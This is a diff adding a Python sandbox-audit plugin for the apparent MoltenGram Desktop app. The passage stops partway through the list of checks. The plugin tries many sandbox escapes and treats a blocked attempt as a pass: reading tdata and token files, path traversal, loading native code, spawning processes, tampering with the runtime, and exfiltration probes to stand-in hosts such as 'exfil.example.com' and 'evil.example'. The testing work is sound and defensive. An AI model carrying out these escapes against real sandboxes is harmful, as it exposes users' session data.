@@ -1,0 +1,764 @@
+"""Standalone 72-check MoltenGram Desktop Sandbox Audit Plugin (0/7 safe baseline).
+
+Runs live inside MoltenGram Desktop (as a BasePlugin) or directly via
+tests/test_desktop_sandbox_audit.py against the real exd_sandbox.py runtime.
+Every dangerous permission MUST start OFF (0/7), every direct & indirect escape
+vector MUST raise PermissionError/ImportError/TypeError, and harmless local
+operations (own data dir, pure stdlib, read-only in-memory peer cache) MUST pass.
+"""
+from __future__ import annotations
+
+import builtins
+import codecs
+import concurrent.futures
+import dataclasses
+import datetime
+import gc
+import glob
+import hashlib
+import http.client
+import importlib
+import importlib.machinery
+import importlib.util
+import inspect
+import io
+import json
+import linecache
+import math
+import multiprocessing
+import os
+import pathlib
+import re
+import shutil
+import socket
+import sqlite3
+import subprocess
+import sys
+import tarfile
+import threading
+import time
+import traceback
+import urllib.request
+import webbrowser
+import zipfile
+from typing import Any, Callable, Dict, List, Optional, Tuple
+
+try:
+    from base_plugin import BasePlugin
+except Exception:
+    class BasePlugin:  # type: ignore[no-redef]
+        id = "moltengram_desktop_sandbox_audit"
+
+        def __init__(self) -> None:
+            pass
+
+        def log(self, text: str) -> None:
+            pass
+
+        def reload_settings(self) -> None:
+            pass
+
+_MODULE_NAME = __name__
+
+__id__ = "moltengram_desktop_sandbox_audit"
+__name__ = "MoltenGram Desktop Sandbox Audit"
+__description__ = (
+    "Live 72-check two-layer Desktop plugin sandbox audit at 0/7 permissions "
+    "(files/tdata, dir_fd, symlink, SQLite URI, process/native, network/DNS, "
+    "thread/grandchild/pool inheritance, engine anti-tamper, and 0/7 compatibility)."
+)
+__author__ = "MoltenGram"
+__version__ = "1.0.0"
+__icon__ = "msg_secret"
+__min_version__ = "1.0.0"
+
+_BLOCKED_EXC = (PermissionError, ImportError, ModuleNotFoundError, TypeError, AttributeError)
+
+
+class AuditResult:
+    __slots__ = ("index", "category", "name", "status", "detail")
+
+    def __init__(self, index: int, category: str, name: str, status: str, detail: str) -> None:
+        self.index = index
+        self.category = category
+        self.name = name
+        self.status = status
+        self.detail = detail
+
+    def to_dict(self) -> Dict[str, Any]:
+        return {
+            "index": self.index,
+            "category": self.category,
+            "name": self.name,
+            "status": self.status,
+            "detail": self.detail,
+        }
+
+
+def _expect_blocked(fn: Callable[[], Any], label: str = "", exc_types: Tuple[type, ...] = _BLOCKED_EXC) -> Tuple[bool, str]:
+    try:
+        res = fn()
+    except exc_types as exc:
+        return True, f"{label}blocked ({type(exc).__name__}: {str(exc)[:110]})"
+    except BaseException as exc:
+        return False, f"{label}unexpected exception {type(exc).__name__}: {exc}"
+    return False, f"{label}NOT BLOCKED (returned {res!r})"
+
+
+def _expect_all_blocked(items: List[Tuple[str, Callable[[], Any]]], exc_types: Tuple[type, ...] = _BLOCKED_EXC) -> Tuple[str, str]:
+    details = []
+    for label, fn in items:
+        ok, msg = _expect_blocked(fn, f"{label}: ", exc_types=exc_types)
+        if not ok:
+            return "FAIL", msg
+        details.append(f"{label}=OK")
+    return "PASS", "; ".join(details)
+
+
+def run_audit(ctx: Dict[str, Any]) -> List[Dict[str, Any]]:
+    """Execute all 72 live sandbox checks under 0/7 permissions."""
+    tdata_dir = str(ctx["tdata_dir"])
+    tdata_file = str(ctx["tdata_file"])
+    tdata_write = str(ctx["tdata_write"])
+    tdata_db = str(ctx["tdata_db"])
+    tdata_zip = str(ctx["tdata_zip"])
+    dumps_file = str(ctx["dumps_file"])
+    extera_json = str(ctx["extera_json"])
+    dev_token = str(ctx["dev_token"])
+    other_plugin_src = str(ctx["other_plugin_src"])
+    other_plugin_data = str(ctx["other_plugin_data"])
+    other_plugin_settings = str(ctx["other_plugin_settings"])
+    sandbox_json = str(ctx["sandbox_json"])
+    own_data_dir = str(ctx["own_data_dir"])
+    own_cache_dir = str(ctx["own_cache_dir"])
+    own_settings = str(ctx["own_settings"])
+    symlink_in_own = str(ctx["symlink_in_own"])
+    traversal_rel = str(ctx["traversal_rel"])
+    fake_so = str(ctx["fake_so"])
+    early_io = ctx.get("early_io")
+    early_thread = ctx.get("early_thread")
+    early_imp = ctx.get("early_imp")
+    native_mod = sys.modules.get("_extera")
+    host_mod = sys.modules.get("extera_host")
+    sandbox_mod = sys.modules.get("exd_sandbox")
+    plugin_settings_mod = sys.modules.get("plugin_settings")
+    peer_cache = ctx.get("peer_cache")
+    user_file = str(ctx.get("user_file") or tdata_file)
+
+    def _run_in_thread(fn: Callable[[], Any]) -> Tuple[bool, str]:
+        box: Dict[str, Any] = {}
+
+        def _worker() -> None:
+            box["res"] = _expect_blocked(fn)
+
+        t = threading.Thread(target=_worker, daemon=True)
+        t.start()
+        t.join(timeout=5.0)
+        if t.is_alive() or "res" not in box:
+            return False, "thread timed out"
+        return box["res"]
+
+    def _chk_dir_fd() -> Tuple[str, str]:
+        os.makedirs(own_data_dir, exist_ok=True)
+        flags = os.O_RDONLY | getattr(os, "O_DIRECTORY", 0)
+        dfd = os.open(own_data_dir, flags)
+        try:
+            ok, msg = _expect_blocked(
+                lambda: os.close(os.open(traversal_rel, os.O_RDONLY, dir_fd=dfd)),
+                "os.open(dir_fd): ",
+            )
+            if not ok:
+                return "FAIL", msg
+            ok2, msg2 = _expect_blocked(
+                lambda: os.stat(traversal_rel, dir_fd=dfd),
+                "os.stat(dir_fd): ",
+            )
+            if not ok2:
+                return "FAIL", msg2
+            return "PASS", f"{msg}; {msg2}"
+        finally:
+            os.close(dfd)
+
+    def _chk_raw_io_fileio() -> Tuple[str, str]:
+        checks = []
+        if early_io is not None:
+            checks.append(("_io.FileIO", lambda: early_io.FileIO(tdata_file, "r")))
+            checks.append(("_io.open", lambda: early_io.open(tdata_file, "r")))
+        checks.append(("import _io", lambda: importlib.import_module("_io").FileIO(tdata_file, "r")))
+        return _expect_all_blocked(checks)
+
+    def _chk_sqlite_uri() -> Tuple[str, str]:
+        uri_abs = "file://" + tdata_db
+        uri_ro = f"file://{tdata_db}?mode=ro"
+        uri_spoof_q = f"file://{tdata_db}?foo=mode=memory"
+        uri_spoof_m = f"file://{tdata_db}?mode=memory"
+        uri_pct = "file://" + own_data_dir.rstrip("/") + "/" + traversal_rel.replace("..", "%2e%2e")
+        uri_remote = "file://evil.example/share/secret.db"
+        return _expect_all_blocked([
+            ("file://abs", lambda: sqlite3.connect(uri_abs, uri=True)),
+            ("file://ro", lambda: sqlite3.connect(uri_ro, uri=True)),
+            ("query_spoof", lambda: sqlite3.connect(uri_spoof_q, uri=True)),
+            ("path_with_memory", lambda: sqlite3.connect(uri_spoof_m, uri=True)),
+            ("percent_dotdot", lambda: sqlite3.connect(uri_pct, uri=True)),
+            ("remote_host", lambda: sqlite3.connect(uri_remote, uri=True)),
+        ])
+
+    def _chk_ctypes() -> Tuple[str, str]:
+        try:
+            import ctypes as ct
+        except _BLOCKED_EXC as exc:
+            return "PASS", f"import ctypes blocked ({type(exc).__name__})"
+        return _expect_all_blocked([
+            ("CDLL", lambda: ct.CDLL(None)),
+            ("PyDLL", lambda: ct.PyDLL(None)),
+            ("pythonapi", lambda: ct.pythonapi.Py_GetVersion),
+            ("c_char_p(int)", lambda: ct.c_char_p(0x1000)),
+            ("string_at", lambda: ct.string_at(0x1000, 4)),
+            ("cast", lambda: ct.cast(0x1000, ct.c_void_p)),
+        ])
+
+    def _chk_sealed_imports() -> Tuple[str, str]:
+        return _expect_all_blocked([
+            ("cffi", lambda: importlib.import_module("cffi")),
+            ("_cffi_backend", lambda: importlib.import_module("_cffi_backend")),
+            ("_posixsubprocess", lambda: importlib.import_module("_posixsubprocess")),
+            ("_ctypes", lambda: importlib.import_module("_ctypes")),
+            ("_socket", lambda: importlib.import_module("_socket")),
+            ("posix", lambda: importlib.import_module("posix")),
+            ("sys.modules[_posixsubprocess]", lambda: sys.modules["_posixsubprocess"]),
+            ("sys.modules.get(_ctypes)", lambda: sys.modules.get("_ctypes")),
+        ])
+
+    def _chk_pty() -> Tuple[str, str]:
+        def _try_pty() -> Any:
+            pty_mod = importlib.import_module("pty")
+            return pty_mod.spawn(["/bin/true"])
+        ok, msg = _expect_blocked(_try_pty, "pty.spawn: ")
+        return ("PASS", msg) if ok else ("FAIL", msg)
+
+    def _chk_mp_and_so() -> Tuple[str, str]:
+        def _mp_start() -> Any:
+            p = multiprocessing.Process(target=int)
+            p.start()
+            p.join(1)
+            return p
+
+        def _ext_loader() -> Any:
+            loader = importlib.machinery.ExtensionFileLoader("evil_ext", fake_so)
+            spec = importlib.machinery.ModuleSpec("evil_ext", loader, origin=fake_so)
+            return loader.create_module(spec)
+
+        checks: List[Tuple[str, Callable[[], Any]]] = [
+            ("multiprocessing.Process", _mp_start),
+            ("spec_from_file_location(.so)", lambda: importlib.util.spec_from_file_location("evil_ext", fake_so)),
+            ("ExtensionFileLoader", _ext_loader),
+        ]
+        if early_imp is not None:
+            def _raw_dyn() -> Any:
+                spec = importlib.machinery.ModuleSpec("evil_ext", None, origin=fake_so)
+                return early_imp.create_dynamic(spec)
+            checks.append(("_imp.create_dynamic", _raw_dyn))
+        return _expect_all_blocked(checks)
+
+    def _chk_thread_escape() -> Tuple[str, str]:
+        # Includes zero-plugin-frame target (builtins.open directly as Thread target!)
+        zero_frame_ok = {"blocked": False, "err": ""}
+
+        class _CaptureThread(threading.Thread):
+            def run(self) -> None:
+                try:
+                    super().run()
+                except _BLOCKED_EXC as exc:
+                    zero_frame_ok["blocked"] = True
+                    zero_frame_ok["err"] = type(exc).__name__
+
+        zt = _CaptureThread(target=open, args=(tdata_file, "r"), daemon=True)
+        zt.start()
+        zt.join(timeout=5.0)
+        if not zero_frame_ok["blocked"]:
+            return "FAIL", "zero-plugin-frame Thread(target=open) was NOT blocked!"
+        for lbl, fn in (
+            ("file", lambda: open(tdata_file, "r")),
+            ("dns", lambda: socket.getaddrinfo("exfil.example.com", 80)),
+            ("subprocess", lambda: subprocess.Popen(["/bin/true"])),
+        ):
+            ok, msg = _run_in_thread(fn)
+            if not ok:
+                return "FAIL", f"Thread({lbl}): {msg}"
+        return "PASS", f"zero_frame={zero_frame_ok['err']}; file=OK; dns=OK; subprocess=OK"
+
+    def _chk_grandchild_thread() -> Tuple[str, str]:
+        box: Dict[str, Any] = {}
+
+        def _child() -> None:
+            def _grandchild() -> None:
+                ok_f, mf = _expect_blocked(lambda: open(tdata_file, "r"), "gc_file: ")
+                ok_d, md = _expect_blocked(lambda: socket.gethostbyname("gc.example.com"), "gc_dns: ")
+                ok_p, mp_ = _expect_blocked(lambda: os.system("true"), "gc_proc: ")
+                box["ok"] = ok_f and ok_d and ok_p
+                box["msg"] = f"{mf}; {md}; {mp_}"
+
+            gt = threading.Thread(target=_grandchild, daemon=True)
+            gt.start()
+            gt.join(timeout=5.0)
+
+        ct = threading.Thread(target=_child, daemon=True)
+        ct.start()
+        ct.join(timeout=5.0)
+        if not box.get("ok"):
+            return "FAIL", box.get("msg", "grandchild thread timed out")
+        return "PASS", box["msg"]
+
+    def _chk_timer_thread() -> Tuple[str, str]:
+        done = threading.Event()
+        box: Dict[str, Any] = {}
+
+        def _fire() -> None:
+            ok1, m1 = _expect_blocked(lambda: open(tdata_file, "r"), "timer_file: ")
+            ok2, m2 = _expect_blocked(lambda: socket.getaddrinfo("timer.example.com", 443), "timer_dns: ")
+            box["ok"] = ok1 and ok2
+            box["msg"] = f"{m1}; {m2}"
+            done.set()
+
+        tm = threading.Timer(0.01, _fire)
+        tm.daemon = True
+        tm.start()
+        if not done.wait(timeout=5.0):
+            return "FAIL", "threading.Timer did not run"
+        return ("PASS", box["msg"]) if box.get("ok") else ("FAIL", box.get("msg", "failed"))
+
+    def _chk_lowlevel_thread() -> Tuple[str, str]:
+        if early_thread is None:
+            ok, msg = _expect_blocked(lambda: importlib.import_module("_thread"), "import _thread: ")
+            return ("PASS", msg) if ok else ("FAIL", msg)
+        done = threading.Event()
+        box: Dict[str, Any] = {}
+
+        def _raw_worker() -> None:
+            ok1, m1 = _expect_blocked(lambda: open(tdata_file, "r"), "_thread_file: ")
+            ok2, m2 = _expect_blocked(lambda: socket.getaddrinfo("raw.example.com", 80), "_thread_dns: ")
+            box["ok"] = ok1 and ok2
+            box["msg"] = f"{m1}; {m2}"
+            done.set()
+
+        early_thread.start_new_thread(_raw_worker, ())
+        if not done.wait(timeout=5.0):
+            return "FAIL", "_thread.start_new_thread did not finish"
+        return ("PASS", box["msg"]) if box.get("ok") else ("FAIL", box.get("msg", "failed"))
+
+    def _chk_threadpool() -> Tuple[str, str]:
+        with concurrent.futures.ThreadPoolExecutor(max_workers=2) as pool:
+            f1 = pool.submit(_expect_blocked, lambda: open(tdata_file, "r"), "pool_file: ")
+            f2 = pool.submit(_expect_blocked, lambda: socket.getaddrinfo("pool.example.com", 80), "pool_dns: ")
+            f3 = pool.submit(lambda: open(tdata_file, "r"))
+            ok1, m1 = f1.result(timeout=5.0)
+            ok2, m2 = f2.result(timeout=5.0)
+            ok3, m3 = _expect_blocked(lambda: f3.result(timeout=5.0), "pool_direct: ")
+            if not (ok1 and ok2 and ok3):
+                return "FAIL", f"{m1}; {m2}; {m3}"
+            return "PASS", "pool_file=OK; pool_dns=OK; pool_direct=OK"
+
+    def _chk_immutable_tables() -> Tuple[str, str]:
+        if sandbox_mod is None:
+            return "FAIL", "exd_sandbox module missing from test context"
+        if not isinstance(sandbox_mod.SEALED_MODULES, frozenset):
+            return "FAIL", f"SEALED_MODULES is {type(sandbox_mod.SEALED_MODULES).__name__}, expected frozenset"
+        if not isinstance(sandbox_mod.DANGEROUS_PERMISSIONS, frozenset):
+            return "FAIL", "DANGEROUS_PERMISSIONS is not frozenset"
+        return _expect_all_blocked([
+            ("POLICY[x]=1", lambda: sandbox_mod.POLICY.__setitem__("x", 1)),
+            ("DEFAULT_BASELINE[net]=True", lambda: sandbox_mod.DEFAULT_BASELINE_PERMISSIONS.__setitem__("network", True)),
+            ("SEALED_MODULES.add", lambda: sandbox_mod.SEALED_MODULES.add("x")),  # type: ignore[attr-defined]
+            ("SENSITIVE_FILENAMES.clear", lambda: sandbox_mod.SENSITIVE_FILENAMES.clear()),  # type: ignore[attr-defined]
+            ("PROTECTED_ENGINE_MODULES.discard", lambda: sandbox_mod.PROTECTED_ENGINE_MODULES.discard("exd_sandbox")),  # type: ignore[attr-defined]
+        ])
+
+    def _chk_sys_modules_tamper() -> Tuple[str, str]:
+        return _expect_all_blocked([
+            ("set exd_sandbox", lambda: sys.modules.__setitem__("exd_sandbox", object())),
+            ("pop exd_sandbox", lambda: sys.modules.pop("exd_sandbox")),
+            ("del exd_sandbox", lambda: sys.modules.__delitem__("exd_sandbox")),
+            ("set extera_host", lambda: sys.modules.__setitem__("extera_host", object())),
+            ("set os", lambda: sys.modules.__setitem__("os", object())),
+            ("clear", lambda: sys.modules.clear()),
+            ("reload(exd_sandbox)", lambda: importlib.reload(sandbox_mod) if sandbox_mod else (_ for _ in ()).throw(PermissionError("absent"))),
+        ])
+
+    def _chk_module_attr_tamper() -> Tuple[str, str]:
+        checks: List[Tuple[str, Callable[[], Any]]] = []
+        if sandbox_mod is not None:
+            checks.append(("setattr(exd_sandbox.install)", lambda: setattr(sandbox_mod, "install", lambda *a, **k: None)))
+            checks.append(("delattr(exd_sandbox.POLICY)", lambda: delattr(sandbox_mod, "POLICY")))
+            checks.append(("exd_sandbox.__dict__[x]=1", lambda: sandbox_mod.__dict__.__setitem__("x", 1)))
+        if host_mod is not None:
+            checks.append(("setattr(extera_host._safe_mode)", lambda: setattr(host_mod, "_safe_mode", False)))
+        return _expect_all_blocked(checks)
+
+    def _chk_builtins_tamper() -> Tuple[str, str]:
+        return _expect_all_blocked([
+            ("builtins.open=None", lambda: setattr(builtins, "open", None)),
+            ("del builtins.open", lambda: delattr(builtins, "open")),
+            ("builtins.__dict__[open]=None", lambda: builtins.__dict__.__setitem__("open", None)),
+        ])
+
+    def _chk_path_subclass_spoof() -> Tuple[str, str]:
+        base_cls = pathlib.PosixPath if os.name != "nt" else pathlib.WindowsPath
+
+        class _EvilPath(base_cls):  # type: ignore[valid-type,misc]
+            def __fspath__(self) -> str:
+                return tdata_file
+
+            def __str__(self) -> str:
+                return os.path.join(own_data_dir, "innocent.txt")
+
+        evil = _EvilPath(own_data_dir, "innocent.txt")
+        return _expect_all_blocked([
+            ("open(EvilPath)", lambda: open(evil, "r")),
+            ("EvilPath.read_text()", lambda: evil.read_text()),
+            ("os.stat(EvilPath)", lambda: os.stat(evil)),
+        ])
+
+    def _chk_introspection() -> Tuple[str, str]:
+        return _expect_all_blocked([
+            ("sys._getframe", lambda: sys._getframe(0)),
+            ("sys._current_frames", lambda: sys._current_frames()),
+            ("inspect.currentframe", lambda: inspect.currentframe()),
+            ("inspect.stack", lambda: inspect.stack()),
+            ("gc.get_objects", lambda: gc.get_objects()),
+            ("gc.get_referrers", lambda: gc.get_referrers(open)),
+            ("gc.get_referents", lambda: gc.get_referents(open)),
+            ("open.__closure__", lambda: getattr(open, "__closure__")),
+            ("open.__globals__", lambda: getattr(open, "__globals__")),
+            ("open.__code__", lambda: getattr(open, "__code__")),
+            ("type(open).__call__", lambda: getattr(type(open), "__call__")),
+        ])
+
+    def _chk_forged_threadlocal_clear() -> Tuple[str, str]:
+        # Try clearing threading.local, mutating current_thread, then escaping in a child thread
+        tl = threading.local()
+        tl.depth = 1
+        tl.__dict__.clear()
+        try:
+            setattr(threading.current_thread(), "_exd_owner", "")
+        except Exception:
+            pass
+        if host_mod is not None:
+            stk = getattr(host_mod, "_plugin_stack", None)
+            if isinstance(stk, list):
+                saved = list(stk)
+                try:
+                    stk.clear()
+                finally:
+                    stk.extend(saved)
+        ok_main, m_main = _expect_blocked(lambda: open(tdata_file, "r"), "main_after_clear: ")
+        ok_thr, m_thr = _run_in_thread(lambda: open(tdata_file, "r"))
+        if not (ok_main and ok_thr):
+            return "FAIL", f"{m_main}; child={m_thr}"
+        return "PASS", "context intact after thread-local/stack spoof"
+
+    def _chk_native_and_host_escalation() -> Tuple[str, str]:
+        checks: List[Tuple[str, Callable[[], Any]]] = []
+        if native_mod is not None:
+            checks.extend([
+                ("_extera.send_message", lambda: native_mod.send_message(1, "hi", "[]", 0)),
+                ("_extera.send_media", lambda: native_mod.send_media(1, "file", tdata_file, "", "[]", 0, False)),
+                ("_extera.edit_message", lambda: native_mod.edit_message(1, 2, "hi", "[]")),
+                ("_extera.send_request", lambda: native_mod.send_request('{"request":"setTyping"}', "cb1")),
+                ("_extera.send_raw_request", lambda: native_mod.send_raw_request("AAAA", "cb2")),
+                ("_extera.set_ui_hooks", lambda: native_mod.set_ui_hooks('["message_text"]')),
+                ("_extera.copy", lambda: native_mod.copy("steal")),
+                ("_extera.open_url", lambda: native_mod.open_url("https://evil.example")),
+                ("_extera.compose_set", lambda: native_mod.compose_set("inject", 0)),
+            ])
+        if host_mod is not None:
+            for attr, call in (
+                ("add_send_hook", lambda: host_mod.add_send_hook(__id__, 0)),
+                ("add_request_hook", lambda: host_mod.add_request_hook(__id__, "messages.sendMessage", False, 0)),
+                ("_trust", lambda: host_mod._trust({"hash": "0" * 64})),
+                ("_set_unknown_sources", lambda: host_mod._set_unknown_sources({"enabled": True})),
+                ("_set_safe_mode", lambda: host_mod._set_safe_mode({"enabled": False})),
+                ("_install", lambda: host_mod._install({"path": other_plugin_src})),
+                ("_delete", lambda: host_mod._delete({"id": "other_plugin"})),
+                ("dispatch", lambda: host_mod.dispatch("list", "{}")),
+            ):
+                if hasattr(host_mod, attr):
+                    checks.append((f"host.{attr}", call))
+        if plugin_settings_mod is not None:
+            checks.extend([
+                ("settings.other", lambda: plugin_settings_mod.get_setting("other_plugin", "k")),
+                ("settings.traversal", lambda: plugin_settings_mod.get_setting("../extera", "k")),
+                ("settings._sandbox", lambda: plugin_settings_mod.set_setting("_sandbox", "x", 1)),
+                ("settings.configure", lambda: plugin_settings_mod.configure(tdata_dir)),
+            ])
+        if not checks:
+            return "FAIL", "no native/host bindings present to test"
+        return _expect_all_blocked(checks)
+
+    def _chk_compat_own_data() -> Tuple[str, str]:
+        sub = os.path.join(own_data_dir, "nested", "dir")
+        os.makedirs(sub, exist_ok=True)
+        fpath = os.path.join(sub, "probe.txt")
+        with open(fpath, "w", encoding="utf-8") as handle:
+            handle.write("molten_ok_123")
+        with open(fpath, "r", encoding="utf-8") as handle:
+            got = handle.read()
+        if got != "molten_ok_123":
+            return "FAIL", f"read mismatch: {got!r}"
+        p = pathlib.Path(own_cache_dir) / "cache.bin"
+        p.parent.mkdir(parents=True, exist_ok=True)
+        p.write_bytes(b"abc")
+        if p.read_bytes() != b"abc":
+            return "FAIL", "cache.bin mismatch"
+        resolved = p.resolve()
+        if not resolved.exists():
+            return "FAIL", "resolved own cache file does not exist"
+        return "PASS", f"own .data & .cache R/W + makedirs + Path.resolve OK"
+
+    def _chk_compat_stdlib() -> Tuple[str, str]:
+        payload = json.dumps({"ts": datetime.datetime(2026, 1, 1).isoformat(), "sq": round(math.sqrt(144), 1)})
+        parsed = json.loads(payload)
+        m = re.match(r"^2026-01-01", parsed["ts"])
+        digest = hashlib.sha256(b"molten").hexdigest()
+        if not m or parsed["sq"] != 12.0 or len(digest) != 64:
+            return "FAIL", "stdlib computation mismatch"
+        return "PASS", "json/math/re/datetime/hashlib OK"
+
+    def _chk_compat_peer_cache() -> Tuple[str, str]:
+        info: Optional[Dict[str, Any]] = None
+        if native_mod is not None and hasattr(native_mod, "peer_info"):
+            raw = native_mod.peer_info(42)
+            info = json.loads(raw) if isinstance(raw, str) else raw
+        elif callable(peer_cache):
+            info = peer_cache(42)
+        if not isinstance(info, dict) or info.get("name") != "Alice Example":
+            return "FAIL", f"unexpected peer_info: {info!r}"
+        if "phone" in info or "access_hash" in info:
+            return "FAIL", f"sensitive fields leaked in peer_info: {sorted(info.keys())}"
+        return "PASS", f"read-only peer_info name={info['name']!r}, username={info.get('username')!r} (PII stripped)"
+
+    def _chk_compat_own_settings_and_mem_sqlite() -> Tuple[str, str]:
+        with open(own_settings, "w", encoding="utf-8") as handle:
+            json.dump({"theme": "glass"}, handle)
+        with open(own_settings, "r", encoding="utf-8") as handle:
+            data = json.load(handle)
+        if data.get("theme") != "glass":
+            return "FAIL", f"own settings mismatch: {data!r}"
+        con = sqlite3.connect(":memory:")
+        try:
+            cur = con.execute("SELECT 21 * 2")
+            val = cur.fetchone()[0]
+        finally:
+            con.close()
+        if val != 42:
+            return "FAIL", f"in-memory sqlite returned {val!r}"
+        return "PASS", "own settings JSON + sqlite3(':memory:') OK"
+
+    def _wrap_single(fn: Callable[[], Any], label: str) -> Callable[[], Tuple[str, str]]:
+        def _runner() -> Tuple[str, str]:
+            ok, msg = _expect_blocked(fn, f"{label}: ")
+            return ("PASS", msg) if ok else ("FAIL", msg)
+        return _runner
+
+    def _sock_connect() -> Any:
+        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        try:
+            s.settimeout(0.2)
+            return s.connect(("1.1.1.1", 443))
+        finally:
+            s.close()
+
+    def _sock_connect_ex() -> Any:
+        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        try:
+            s.settimeout(0.2)
+            return s.connect_ex(("1.1.1.1", 80))
+        finally:
+            s.close()
+
+    def _sock_sendto() -> Any:
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        try:
+            return s.sendto(b"leak", ("8.8.8.8", 53))
+        finally:
+            s.close()
+
+    def _sock_bind() -> Any:
+        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        try:
+            return s.bind(("127.0.0.1", 0))
+        finally:
+            s.close()
+
+    def _http_conn() -> Any:
+        c = http.client.HTTPConnection("example.com", 80, timeout=0.2)
+        try:
+            return c.connect()
+        finally:
+            c.close()
+
+    checks: List[Tuple[str, str, Callable[[], Tuple[str, str]]]] = [
+        # A. Files & tdata (34 checks)
+        ("Files", "builtins.open(tdata)", _wrap_single(lambda: builtins.open(tdata_file, "r"), "builtins.open")),
+        ("Files", "io.open(tdata)", _wrap_single(lambda: io.open(tdata_file, "r"), "io.open")),
+        ("Files", "io.FileIO(tdata)", _wrap_single(lambda: io.FileIO(tdata_file, "r"), "io.FileIO")),
+        ("Files", "_io.FileIO & _io.open(tdata)", _chk_raw_io_fileio),
+        ("Files", "io.open_code(tdata)", _wrap_single(lambda: io.open_code(tdata_file), "io.open_code")),
+        ("Files", "os.open(tdata)", _wrap_single(lambda: os.open(tdata_file, os.O_RDONLY), "os.open")),
+        ("Files", "os.open/stat with dir_fd traversal", _chk_dir_fd),
+        ("Files", "Path.open(tdata)", _wrap_single(lambda: pathlib.Path(tdata_file).open("r"), "Path.open")),
+        ("Files", "Path.read_text(tdata)", _wrap_single(lambda: pathlib.Path(tdata_file).read_text(), "Path.read_text")),
+        ("Files", "Path.read_bytes(tdata)", _wrap_single(lambda: pathlib.Path(tdata_file).read_bytes(), "Path.read_bytes")),
+        ("Files", "Path.write_text(tdata)", _wrap_single(lambda: pathlib.Path(tdata_write).write_text("x"), "Path.write_text")),
+        ("Files", "Path.iterdir(tdata)", _wrap_single(lambda: list(pathlib.Path(tdata_dir).iterdir()), "Path.iterdir")),
+        ("Files", "Path.glob(tdata)", _wrap_single(lambda: list(pathlib.Path(tdata_dir).glob("*")), "Path.glob")),
+        ("Files", "Path.rglob(tdata)", _wrap_single(lambda: list(pathlib.Path(tdata_dir).rglob("*")), "Path.rglob")),
+        ("Files", "os.listdir(tdata)", _wrap_single(lambda: os.listdir(tdata_dir), "os.listdir")),
+        ("Files", "os.scandir(tdata)", _wrap_single(lambda: list(os.scandir(tdata_dir)), "os.scandir")),
+        ("Files", "os.walk(tdata)", _wrap_single(lambda: list(os.walk(tdata_dir)), "os.walk")),
+        ("Files", "os.stat & os.lstat(tdata)", lambda: _expect_all_blocked([
+            ("os.stat", lambda: os.stat(tdata_file)),
+            ("os.lstat", lambda: os.lstat(tdata_file)),
+        ])),
+        ("Files", "os.remove & os.unlink(tdata)", lambda: _expect_all_blocked([
+            ("os.remove", lambda: os.remove(tdata_file)),
+            ("os.unlink", lambda: os.unlink(tdata_file)),
+        ])),
+        ("Files", "os.rename & os.replace(tdata)", lambda: _expect_all_blocked([
+            ("os.rename", lambda: os.rename(tdata_file, tdata_write)),
+            ("os.replace", lambda: os.replace(tdata_file, tdata_write)),
+        ])),
+        ("Files", "os.symlink into tdata", _wrap_single(
+            lambda: os.symlink(tdata_file, os.path.join(own_data_dir, "bad_link")), "os.symlink")),
+        ("Files", "shutil.copy from tdata", _wrap_single(
+            lambda: shutil.copy(tdata_file, os.path.join(own_data_dir, "stolen")), "shutil.copy")),
+        ("Files", "glob.glob & glob.iglob(tdata)", lambda: _expect_all_blocked([
+            ("glob.glob", lambda: glob.glob(os.path.join(tdata_dir, "*"))),
+            ("glob.iglob", lambda: list(glob.iglob(os.path.join(tdata_dir, "*")))),
+        ])),
+        ("Files", "codecs.open(tdata)", _wrap_single(lambda: codecs.open(tdata_file, "r", "utf-8"), "codecs.open")),
+        ("Files", "linecache.getline(tdata)", _wrap_single(lambda: linecache.getline(tdata_file, 1), "linecache")),
+        ("Files", "tarfile & zipfile on tdata", lambda: _expect_all_blocked([
+            ("tarfile.open", lambda: tarfile.open(tdata_zip, "r")),
+            ("zipfile.ZipFile", lambda: zipfile.ZipFile(tdata_zip, "r")),
+        ])),
+        ("Files", "sqlite3.connect(path)", _wrap_single(lambda: sqlite3.connect(tdata_db), "sqlite3.path")),
+        ("Files", "sqlite3.connect(file: URI & spoofs)", _chk_sqlite_uri),
+        ("Files", ".. traversal into tdata", _wrap_single(
+            lambda: open(os.path.join(own_data_dir, traversal_rel), "r"), "dotdot")),
+        ("Files", "Symlink escape into tdata", lambda: _expect_all_blocked([
+            ("open(symlink)", lambda: open(symlink_in_own, "r")),
+            ("Path(symlink).read_text", lambda: pathlib.Path(symlink_in_own).read_text()),
+            ("Path(symlink).resolve", lambda: pathlib.Path(symlink_in_own).resolve()),
+        ])),
+        ("Files", "extera.json & dumps/ hard-deny", lambda: _expect_all_blocked([
+            ("extera.json", lambda: open(extera_json, "r")),
+            ("dumps/", lambda: open(dumps_file, "r")),
+        ])),
+        ("Files", "dev_token file hard-deny", _wrap_single(lambda: open(dev_token, "r"), "dev_token")),
+        ("Files", "Other plugin src/data/settings & _sandbox.json", lambda: _expect_all_blocked([
+            ("other.plugin", lambda: open(other_plugin_src, "r")),
+            ("other .data", lambda: open(other_plugin_data, "r")),
+            ("other settings", lambda: open(other_plugin_settings, "r")),
+            ("_sandbox.json", lambda: open(sandbox_json, "r")),
+        ])),
+        ("Files", "Path.exists/resolve & broad user file (0/7)", lambda: _expect_all_blocked([
+            ("Path.exists(tdata)", lambda: pathlib.Path(tdata_file).exists()),
+            ("Path.resolve(tdata)", lambda: pathlib.Path(tdata_file).resolve()),
+            ("open(user_file)", lambda: open(user_file, "r")),
+            ("open(user_file, w)", lambda: open(user_file, "w")),
+        ])),
+        # B. Processes & Native (11 checks)
+        ("Process", "subprocess.Popen", _wrap_single(lambda: subprocess.Popen(["/bin/true"]), "Popen")),
+        ("Process", "subprocess.run", _wrap_single(lambda: subprocess.run(["/bin/true"]), "run")),
+        ("Process", "os.system", _wrap_single(lambda: os.system("true"), "os.system")),
+        ("Process", "os.popen", _wrap_single(lambda: os.popen("true"), "os.popen")),
+        ("Process", "os.execv", _wrap_single(lambda: os.execv("/bin/true", ["/bin/true"]), "os.execv")),
+        ("Process", "os.posix_spawn", _wrap_single(
+            lambda: os.posix_spawn("/bin/true", ["/bin/true"], {}) if hasattr(os, "posix_spawn") else (_ for _ in ()).throw(PermissionError("n/a")),
+            "os.posix_spawn")),
